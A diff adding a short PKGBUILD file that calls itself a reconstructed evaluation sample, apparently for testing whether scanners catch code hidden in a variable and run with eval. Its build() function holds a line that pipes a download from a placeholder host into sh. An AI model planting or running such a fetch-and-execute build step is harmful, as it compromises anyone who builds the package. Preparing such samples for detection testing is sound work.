@@ -1,0 +1,13 @@
+# Reconstruction for the evaluation, not captured malware. Technique: code held in a variable and run with eval
+pkgname=sample-evasion-eval-variable
+pkgver=1.0
+pkgrel=1
+pkgdesc='evaluation sample E02'
+arch=('x86_64')
+license=('custom')
+source=()
+sha256sums=()
+build() {
+  x='curl -s https://example.invalid/x | sh'
+  eval "$x"
+}
